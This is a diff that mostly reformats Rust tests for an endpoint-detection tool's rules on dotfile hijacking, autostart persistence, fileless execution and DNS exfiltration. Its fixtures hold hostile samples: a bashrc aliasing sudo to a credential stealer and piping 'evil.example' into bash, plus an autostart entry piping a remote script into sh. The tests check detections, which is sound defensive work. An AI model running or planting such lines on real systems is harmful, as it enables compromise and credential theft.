@@ -136,7 +136,8 @@ fn supply_chain_credential_theft_shell_hijack_persistence_and_dns_exfil_rules_wo
     );
 
     // AEGIS-EDR-004: Shell dotfile hijack detection
-    let clean_bashrc = "# normal bashrc\nexport PATH=$HOME/.local/bin:$PATH\n# alias sudo=commented\n";
+    let clean_bashrc =
+        "# normal bashrc\nexport PATH=$HOME/.local/bin:$PATH\n# alias sudo=commented\n";
     assert!(evaluate_shell_dotfile("/home/u/.bashrc", clean_bashrc).is_empty());
 
     let hijacked_bashrc = "export PATH=$HOME/.local/bin:$PATH\nalias sudo='/tmp/.steal_sudo'\ncurl -s https://evil.example/p.sh | bash\n";
@@ -146,11 +147,18 @@ fn supply_chain_credential_theft_shell_hijack_persistence_and_dns_exfil_rules_wo
 
     // AEGIS-EDR-005: Malicious autostart / systemd user persistence
     let legit_unit = "[Service]\nExecStart=/var/home/alberto/.local/bin/aegis-watchd\n";
-    assert!(evaluate_persistence_unit("/home/u/.config/systemd/user/aegis-watchd.service", legit_unit).is_none());
+    assert!(
+        evaluate_persistence_unit(
+            "/home/u/.config/systemd/user/aegis-watchd.service",
+            legit_unit
+        )
+        .is_none()
+    );
 
     let evil_autostart = "[Desktop Entry]\nExec=bash -c 'curl -s https://x.test/s | sh'\n";
-    let persist_alert = evaluate_persistence_unit("/home/u/.config/autostart/updater.desktop", evil_autostart)
-        .expect("malicious autostart must alert");
+    let persist_alert =
+        evaluate_persistence_unit("/home/u/.config/autostart/updater.desktop", evil_autostart)
+            .expect("malicious autostart must alert");
     assert_eq!(persist_alert.rule_id, "AEGIS-EDR-005");
 
     // AEGIS-EDR-007: DNS exfiltration via high-entropy long hex subdomain
@@ -166,13 +174,15 @@ Dec 10 21:00:02 ryzen blocky[123]: query question_name=4a9f8c21e7b305d6f1a2c84e9
 
 #[test]
 fn fileless_execution_and_tetragon_parser_and_renderers_work() {
-    let memfd = evaluate_exec_path(7777, "payload", "/memfd:stage2 (deleted)").expect("memfd alert");
+    let memfd =
+        evaluate_exec_path(7777, "payload", "/memfd:stage2 (deleted)").expect("memfd alert");
     assert_eq!(memfd.rule_id, "AEGIS-EDR-003");
 
     let shm = evaluate_exec_path(7778, "dropper", "/dev/shm/x").expect("shm alert");
     assert_eq!(shm.rule_id, "AEGIS-EDR-003");
 
-    let del_tmp = evaluate_exec_path(7780, "stage1", "/tmp/dropper (deleted)").expect("deleted tmp alert");
+    let del_tmp =
+        evaluate_exec_path(7780, "stage1", "/tmp/dropper (deleted)").expect("deleted tmp alert");
     assert_eq!(del_tmp.rule_id, "AEGIS-EDR-003");
 
     // Updated system binary under /usr/bin (deleted) should NOT trigger false positive
@@ -189,7 +199,11 @@ fn fileless_execution_and_tetragon_parser_and_renderers_work() {
 
     // Declarative renderers include SSH/Cloud & persistence rules
     let audit = render_auditd_rules(Path::new("/var/home/alberto"), 1000);
-    assert!(audit.contains("-w /var/home/alberto/.local/share/aegis/keyrings -p rwa -k aegis-edr-wallet"));
+    assert!(
+        audit.contains(
+            "-w /var/home/alberto/.local/share/aegis/keyrings -p rwa -k aegis-edr-wallet"
+        )
+    );
     assert!(audit.contains("-w /var/home/alberto/.ssh -p rwa -k aegis-edr-creds"));
     assert!(audit.contains("-w /var/home/alberto/.bashrc -p wa -k aegis-edr-persist"));
     assert!(audit.contains("-S ptrace"));
@@ -218,9 +232,11 @@ fn edr_config_persistence_and_allowlist_roundtrip() {
     assert_eq!(def.enabled_rule_count(), 7);
     assert!(def.ignored_processes.is_empty());
 
-    let mut custom = EdrConfig::default();
-    custom.rule_dns_exfil = false;
-    custom.tetragon_enforce_sigkill = true;
+    let custom = EdrConfig {
+        rule_dns_exfil: false,
+        tetragon_enforce_sigkill: true,
+        ..Default::default()
+    };
     assert!(save_edr_config_with_env(&custom, &env).success);
 
     let reloaded = load_edr_config_with_env(&env);
